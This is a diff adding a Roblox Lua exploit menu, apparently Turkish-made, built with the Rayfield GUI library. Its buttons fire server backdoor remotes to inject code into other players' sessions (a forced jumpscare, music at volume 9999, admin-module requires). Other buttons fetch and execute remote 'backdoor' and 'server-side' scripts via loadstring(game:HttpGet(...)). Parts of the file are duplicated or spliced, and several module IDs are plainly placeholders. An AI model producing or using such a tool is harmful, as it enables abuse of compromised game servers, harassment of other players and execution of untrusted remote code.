@@ -1,0 +1,158 @@
+local Rayfield = loadstring(game:HttpGet('https://sirius.menu/rayfield'))()
+local playerName = game.Players.LocalPlayer.Name
+
+local Window = Rayfield:CreateWindow({
+    Name = "XXXOMER12345678 SERVER SİDEX VERSİYON 🪐",
+    LoadingTitle = "SERVER SİDEX BY XXXOMER12345678 🎗️",
+    LoadingSubtitle = "Pro Ultra GUI",
+    ConfigurationSaving = {Enabled = false},
+    Discord = {Enabled = false},
+    KeySystem = false,
+})
+
+-- SEKME 1: REQUIRE 👨‍💻
+local Tab1 = Window:CreateTab("REQUİRE 👨‍💻", 4483362458)
+Tab1:CreateSection("Komutlar")
+
+local Buttons = {
+    {Name = "Polarina 🟣", Code = [[
+local args = {[1] = "require(123255432303221):Pload('%s')"}
+game:GetService("ReplicatedStorage").RemoteEvent:FireServer(unpack(args))
+]]},
+    {Name = "Hint Fe", Code = [[
+local args = {[1] = "h=Instance.new('Hint') h.Parent=workspace h.Text='XXXOMER12345678 SERVER SİDEX DİSCORD NAME: bypasskey_' wait(9999) h:Destroy()"}
+game:GetService("JointsService")._FEBYPASS32:FireServer(unpack(args))
+]]},
+    {Name = "Music Fe", Code = [[
+local args = {[1] = "local s=Instance.new('Sound', workspace) s.Name='LuauXMusic' s.SoundId='rbxassetid://90633493909304' s.Volume=999 s.Looped=true s:Play()"}
+game:GetService("JointsService")._FEBYPASS32:FireServer(unpack(args))
+]]},
+    {Name = "Jumpscare FE", Code = [[
+local args = {[1] = "for _,p in pairs(game.Players:GetPlayers()) do local gui=Instance.new('ScreenGui') gui.Name='JumpScareGUI' gui.ResetOnSpawn=false gui.Parent=p:FindFirstChildOfClass('PlayerGui') local img=Instance.new('ImageLabel') img.Size=UDim2.new(1,0,1,0) img.Position=UDim2.new(0,0,0,0) img.BackgroundTransparency=1 img.Image='rbxassetid://BURAYA RESİM İD KOY' img.ImageTransparency=1 img.Parent=gui local sound=Instance.new('Sound') sound.SoundId='rbxassetid://247893371' sound.Volume=9999 sound.Parent=gui sound:Play() game:GetService('TweenService'):Create(img,TweenInfo.new(0.2),{ImageTransparency=0}):Play() spawn(function() for j=1,100 do if img and img.Parent then img.Position=UDim2.new(0,math.random(-10,10),0,math.random(-10,10)) wait(0.01) end end img.Position=UDim2.new(0,0,0,0) end) delay(6,function() if img and img.Parent then game:GetService('TweenService'):Create(img,TweenInfo.new(0.3),{ImageTransparency=1}):Play() end wait(2) if gui and gui.Parent then gui:Destroy() end end) end"}
+game:GetService("JointsService")._FEBYPASS32:FireServer(unpack(args))
+]]},
+    {Name = "Free Admin 🎗️ FE", Code = [[
+local args = {[1] = "require(7192763922).load('%s')"}
+game:GetService("JointsService")._FEBYPASS32:FireServer(unpack(args))
+]]},
+    {Name = "R6 FE", Code = [[
+local args = {[1] = "require(3436957371):r6('%s')"}
+game:GetService("JointsService")._FEBYPASS32:FireServer(unpack(args))
+]]}
+}
+
+for _, btn in pairs(Buttons) do
+    Tab1:CreateButton({
+        Name = btn.Name,
+        Callback = function()
+            local code
+            if btn.Code:find("%%s") then
+                code = string.format(btn.Code, playerName)
+            else
+                code = btn.Code
+            end
+            loadstring(code)()
+        end,
+    })
+end
+
+-- SEKME 2: SERVER 📷 SİDEX
+local Tab2 = Window:CreateTab("SERVER 📷 SİDEX", 4483362458)
+Tab2:CreateSection("Server Komutları")
+
+-- SEKME 3: SS 🪐
+local Tab3 = Window:CreateTab("SS 🪐", 4483362458)
+Tab3:CreateSection("SS Komutları")-- SEKME 2: SERVER 📷 SİDEX
+local Tab2 = Window:CreateTab("SERVER 📷 SİDEX", 4483362458)
+Tab2:CreateSection("Server Komutları")
+
+Tab2:CreateButton({
+    Name = "Server Side",
+    Callback = function()
+        loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Server-side-skip-by-team-l00wkidd-23969"))()
+    end,
+})
+
+Tab2:CreateButton({
+    Name = "Backdoor",
+    Callback = function()
+        loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Sheldoni-Backdoor-v666-43336"))()
+    end,
+})
+
+Tab2:CreateButton({
+    Name = "Rosy backdoor",
+    Callback = function()
+        loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Rosys-Backdoor-Scanner-44276"))()
+    end,
+})
+
+Tab2:CreateButton({
+    Name = "xxxomer12345678 Side free versiyon",
+    Callback = function()
+        loadstring(game:HttpGet("https://raw.githubusercontent.com/xxxhubTeaamammama/xxxomer12345678Side/refs/heads/main/ServerSideNoxxxomer12345678Side"))()
+    end,
+})
+
+Tab2:CreateButton({
+    Name = "Scan",
+    Callback = function()
+        loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Skibidihawkexecutor-43887"))()
+    end,
+})-- SEKME 1: REQUIRE 👨‍💻 genişletilmiş versiyon
+local AdditionalButtons = {
+    {Name = "Advanced Require 1", Code = [[
+local args = {[1] = "require(1234567890):AdvancedLoad('%s')"}
+game:GetService("ReplicatedStorage").RemoteEvent:FireServer(unpack(args))
+]]},
+    {Name = "Advanced Require 2", Code = [[
+local args = {[1] = "require(9876543210):UltraLoad('%s')"}
+game:GetService("ReplicatedStorage").RemoteEvent:FireServer(unpack(args))
+]]},
+    {Name = "FE Bypass Loader", Code = [[
+local args = {[1] = "require(1122334455).LoadFEBypass('%s')"}
+game:GetService("ReplicatedStorage").RemoteEvent:FireServer(unpack(args))
+]]},
+    {Name = "Server Exploit Loader", Code = [[
+local args = {[1] = "require(5566778899).ServerLoad('%s')"}
+game:GetService("ReplicatedStorage").RemoteEvent:FireServer(unpack(args))
+]]},
+}
+
+for _, btn in pairs(AdditionalButtons) do
+    Tab1:CreateButton({
+        Name = btn.Name,
+        Callback = function()
+            local code
+            if btn.Code:find("%%s") then
+                code = string.format(btn.Code, playerName)
+            else
+                code = btn.Code
+            end
+            loadstring(code)()
+        end,
+    })
+end-- SEKME 3: SS 🪐
+local Tab3 = Window:CreateTab("SS 🪐", 4483362458)
+Tab3:CreateSection("SS Komutları")
+
+Tab3:CreateButton({
+    Name = "LALOL BEST",
+    Callback = function()
+        loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Lalol-Hub-why-44490"))()
+    end,
+})
+
+Tab3:CreateButton({
+    Name = "LUALU BACKDOOR SS BEST",
+    Callback = function()
+        loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Luau-x-SS-v2-42394"))()
+    end,
+})
+
+Tab3:CreateButton({
+    Name = "Bany Side 1️⃣",
+    Callback = function()
+        loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Bany-side-28741"))()
+    end,
+})
